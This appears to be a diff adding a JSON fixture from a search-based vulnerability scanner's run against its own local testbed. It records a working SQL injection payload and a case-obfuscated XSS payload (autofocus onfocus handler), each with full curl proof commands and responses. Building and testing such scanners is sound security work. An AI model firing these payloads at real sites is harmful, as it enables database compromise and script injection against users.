@@ -1,0 +1,39 @@
+{
+  "_note": "Recorded from a real search-based exploitation run against the SBVF testbed (testbed/app.py). Payloads, HTTP status and evidence are the actual values SBVF produced; host normalized to 127.0.0.1:8000.",
+  "sqli": {
+    "confirmed": true,
+    "endpoint": "/sqli/error",
+    "param": "name",
+    "algorithm": "Cuckoo Search",
+    "payload": "'))  OR 'a'='a%00",
+    "proof": {
+      "curl": "curl -i -X GET 'http://127.0.0.1:8000/sqli/error?name=%27%29%29++OR+%27a%27%3D%27a%2500'",
+      "method": "GET",
+      "url": "http://127.0.0.1:8000/sqli/error?name=%27%29%29++OR+%27a%27%3D%27a%2500",
+      "status": "500",
+      "why": "The injected SQL changed the response compared with a benign request (a database error or a different result).",
+      "evidence": "<!doctype html><html><body><p>SQL error: near &quot;)&quot;: syntax error</p></body></html>",
+      "elapsed_ms": "32",
+      "timestamp": "2026-12-21T20:14:47Z",
+      "baseline": "{'status': 200, 'length': 56}",
+      "length": "91"
+    }
+  },
+  "xss": {
+    "confirmed": true,
+    "endpoint": "/xss/reflect_raw",
+    "param": "q",
+    "algorithm": "Genetic Algorithm",
+    "payload": "</dIv><TeXtArEa aUtOfOcUs oNfOcUs=aLeRt(1)>",
+    "proof": {
+      "curl": "curl -i -X GET 'http://127.0.0.1:8000/xss/reflect_raw?q=%3C%2FdIv%3E%3CTeXtArEa+aUtOfOcUs+oNfOcUs%3DaLeRt%281%29%3E'",
+      "method": "GET",
+      "url": "http://127.0.0.1:8000/xss/reflect_raw?q=%3C%2FdIv%3E%3CTeXtArEa+aUtOfOcUs+oNfOcUs%3DaLeRt%281%29%3E",
+      "status": "200",
+      "why": "The payload is reflected unescaped in the HTML response, so it would run in a victim's browser.",
+      "evidence": "<!doctype html><html><body><p>search result for: </dIv><TeXtArEa aUtOfOcUs oNfOcUs=aLeRt(1)></p></body></html>",
+      "elapsed_ms": "32",
+      "timestamp": "2026-12-21T20:14:47Z"
+    }
+  }
+}
